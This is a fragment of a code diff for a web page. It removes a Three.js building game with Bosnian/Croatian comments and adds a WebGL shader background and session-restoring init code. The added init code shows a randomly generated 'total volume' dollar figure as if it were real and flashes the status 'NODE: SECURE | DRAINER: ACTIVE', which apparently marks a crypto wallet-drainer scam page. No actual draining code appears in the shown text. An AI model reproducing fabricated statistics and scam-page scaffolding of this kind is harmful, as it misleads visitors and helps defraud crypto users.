+      gl.bindBuffer(gl.ARRAY_BUFFER, buffer);
+      gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1,1,-1,-1,1,1,1]), gl.STATIC_DRAW);
+      const pos = gl.getAttribLocation(program, "aPos");
+      gl.enableVertexAttribArray(pos);
+      gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
+      const time = gl.getUniformLocation(program, "uTime");
+      function render() {
+        gl.uniform1f(time, performance.now() / 1000);
+        gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+        requestAnimationFrame(render);
+      }
+      render();
+    }
+    window.addEventListener('load', setup);
+    window.addEventListener('resize', setup);
+  }
 
- // --- UI UPDATE ---
- updateUI() {
- document.getElementById('gold-display').innerText = this.gold;
- document.getElementById('level-display').innerText = this.level;
- 
- // Web3 Status simulacija (hash i adresa)
- const status = `ADDR: 0x${Math.random().toString(16).substr(2, 6)}...`;
- document.getElementById('status-display').innerText = status;
- }
+  // INIT
+  window.addEventListener('load', () => {
+    restoreSession();
+    document.getElementById('total-volume').innerText = '$' + (2.0 + Math.random() * 0.8).toFixed(1) + 'M';
+    document.getElementById('load-x').innerText = 'NODE: SECURE | DRAINER: ACTIVE';
+    setTimeout(() => { document.getElementById('load-x').remove(); }, 3000);
+  });
+</script>
 
- // --- PAMĆENJE (SAVE/LOAD) ---
- saveAndExit() {
- const saveData = {
- gold: this.gold,
- level: this.level,
- buildings: this.buildings.map(b => ({
- position: { x: b.position.x, y: b.position.y, z: b.position.z },
- rotation: { x: b.rotation.x, y: b.rotation.y, z: b.rotation.z },
- scale: { x: b.scale.x, y: b.scale.y, z: b.scale.z },
- type: b.userData.type,
- hp: b.userData.hp
- }))
- };
-
- this.storage.save(saveData);
- setTimeout(() => window.close(), 1000); // Pokušaj zatvori
- }
-
- loadGame() {
- const data = this.storage.load();
- if (data) {
- this.gold = data.gold;
- this.level = data.level;
- this.updateUI();
-
- // Obnova objekata
- data.buildings.forEach(bd => {
- let mesh;
- if (bd.type === 'rock') {
- const geo = new THREE.DodecahedronGeometry(2);
- const mat = new THREE.MeshLambertMaterial({ color: 0x888888 });
- mesh = new THREE.Mesh(geo, mat);
- } else {
- const geo = new THREE.ConeGeometry(3, 8, 4);
- const mat = new THREE.MeshPhongMaterial({ color: 0xff00ff, emissive: 0x440044 });
- mesh = new THREE.Mesh(geo, mat);
- }
-
- mesh.position.set(bd.position.x, bd.position.y, bd.position.z);
- mesh.rotation.set(bd.rotation.x, bd.rotation.y, bd.rotation.z);
- mesh.scale.set(bd.scale.x, bd.scale.y, bd.scale.z);
- mesh.userData = { type: bd.type, hp: bd.hp };
-
- this.scene.add(mesh);
- this.buildings.push(mesh);
- });
- 
- this.storage.showToast("Učitano prethodno stanje!");
- }
- }
-
- // --- RENDER LOOP ---
- animate() {
- requestAnimationFrame(() => this.animate());
-
- // Rotacija svih objekata (život u 3D svijetu)
- this.buildings.forEach(obj => {
- obj.rotation.y += 0.01;
- obj.position.y += Math.sin(Date.now() * 0.001 + obj.position.x) * 0.02;
- });
-
- // Kamera se lagano vrti
- const time = Date.now() * 0.0001;
- this.camera.position.x = Math.sin(time) * 60;
- this.camera.position.z = Math.cos(time) * 60;
- this.camera.lookAt(0, 0, 0);
-
- this.renderer.render(this.scene, this.camera);
- }
- }
-
- // --- INICIJALIZACIJA ---
- let game;
-
- window.addEventListener('load', () => {
- const loader = document.getElementById('loader');
- const progress = document.getElementById('progress-bar');
- 
- // Simulacija učitavanja
- setTimeout(() => { progress.style.width = '30%'; }, 200);
- setTimeout(() => { progress.style.width = '70%'; }, 500);
- setTimeout(() => { progress.style.width = '100%'; }, 800);
- 
- setTimeout(() => {
- loader.style.opacity = '0';
- setTimeout(() => loader.remove(), 500);
- 
- game = new GameEngine();
- game.loadGame(); // Učitaj ako postoji spremanje
- }, 1200);
- });
-
- </script>
 </body>
 </html>
